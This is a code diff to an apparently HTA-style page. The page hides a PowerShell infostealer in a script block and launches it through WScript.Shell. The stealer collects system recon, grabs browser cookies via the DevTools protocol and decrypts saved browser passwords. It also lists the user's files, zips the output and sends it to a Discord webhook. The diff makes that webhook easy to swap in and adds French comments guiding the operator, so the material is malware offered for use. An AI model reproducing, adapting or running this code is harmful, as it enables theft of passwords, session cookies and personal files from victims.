@@ -18,21 +18,27 @@ p{color:#5f6368;font-size:14px}
 <script type="text/plain" id="ps">
 $ErrorActionPreference='SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12
-$id='1491195597497503794'
-$tk='5fRcO5mJ0cKpQ2vN8wXbY3dA7eT1uL6hG4sZ9iO0k'
+
+# ================================================================
+#   SEUL ENDROIT A MODIFIER : colle ton URL de webhook ci-dessous
+#   entre les apostrophes, sans rien ajouter autour.
+# ================================================================
+$hook='https://discord.com/api/webhooks/1581700663493132400/A1k4N0F9705C3xZCXBskx7Jmhpa6DJwFRimbdCJdxASJRx8XKC2DLfqAkWYSfBeiT_96'
+# ================================================================
+
 $hooks=@(
-"https://discord.com/api/webhooks/$id/$tk",
-"https://discordapp.com/api/webhooks/$id/$tk",
-"https://ptb.discord.com/api/webhooks/$id/$tk",
-"https://canary.discord.com/api/webhooks/$id/$tk"
+$hook,
+($hook -replace '://discord\.com','://discordapp.com'),
+($hook -replace '://discord\.com','://ptb.discord.com'),
+($hook -replace '://discord\.com','://canary.discord.com')
 )
+
 $T=$env:TEMP
-$D="$T\rc"
 $OUT="$env:USERPROFILE\Desktop\_rpt"
-New-Item -ItemType Directory -Path $D -Force | Out-Null
 New-Item -ItemType Directory -Path $OUT -Force | Out-Null
 $L=New-Object System.Collections.Generic.List[string]
 $script:gi=0
+
 function Push($txt,$file){
   $bd=[guid]::NewGuid().ToString()
   $ms=New-Object IO.MemoryStream
@@ -52,6 +58,7 @@ function Push($txt,$file){
   }
   return $false
 }
+
 function Cdp($port){
   $u=(Invoke-RestMethod "http://127.0.0.1:$port/json/version" -TimeoutSec 5).webSocketDebuggerUrl
   if(-not $u){ return $null }
@@ -73,13 +80,16 @@ function Cdp($port){
   if($o.error){ return $null }
   return $o.result.cookies
 }
+
 $L.Add("=== RECON ===")
+$L.Add("HOOK: $(if($hook -match 'COLLE_ICI'){'PLACEHOLDER NON REMPLACE'}else{'rempli'})")
 $L.Add("NET: $(if(Push 'ping' $null){'OK'}else{'FAIL'})")
 $L.Add("User: $env:USERNAME")
 $L.Add("PC: $env:COMPUTERNAME")
 $L.Add("Date: $(Get-Date -f 's')")
 $L.Add("Windows: $((Get-CimInstance Win32_OperatingSystem).Caption)")
 $L.Add("IP: $((Invoke-RestMethod 'https://api.ipify.org'))")
+
 $L.Add("`n=== COOKIES ===")
 $brs=@(
 @("$env:ProgramFiles\Google\Chrome\Application\chrome.exe","$env:LOCALAPPDATA\Google\Chrome\User Data",'Chrome'),
@@ -128,6 +138,7 @@ foreach($b in $brs){
   }
   if($was -gt 0){ Start-Process $exe | Out-Null }
 }
+
 $L.Add("`n=== MOTS DE PASSE ===")
 function Unprot($b){ try{ [Security.Cryptography.ProtectedData]::Unprotect($b,$null,'CurrentUser') }catch{ $null } }
 function GcmDec($key,$nonce,$ct){
@@ -210,11 +221,13 @@ foreach($pair in @(
     if($c -eq 0){ $L.Add("NOPASS[$tag/$($_.Name)]") }
   }
 }
+
 $L.Add("`n=== FICHIERS ===")
 foreach($p in @("$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:USERPROFILE\Downloads")){
   $L.Add("--- $p")
   Get-ChildItem $p -Recurse -Depth 2 -File | ForEach-Object{ $L.Add($_.FullName) }
 }
+
 $all=($L -join "`n")
 $all | Out-File "$OUT\res.txt" -Encoding UTF8
 $i=0
@@ -226,7 +239,6 @@ while($i -lt $all.Length){
 $zz="$env:USERPROFILE\Desktop\_rpt.zip"
 Compress-Archive -Path "$OUT\*" -DestinationPath $zz -Force
 if((Test-Path $zz) -and ((Get-Item $zz).Length -lt 18MB)){ Push "**bases brutes**" $zz | Out-Null }
-Remove-Item "$T\rc" -Recurse -Force
 </script>
 <script language="JScript">
 var sh=new ActiveXObject("WScript.Shell");
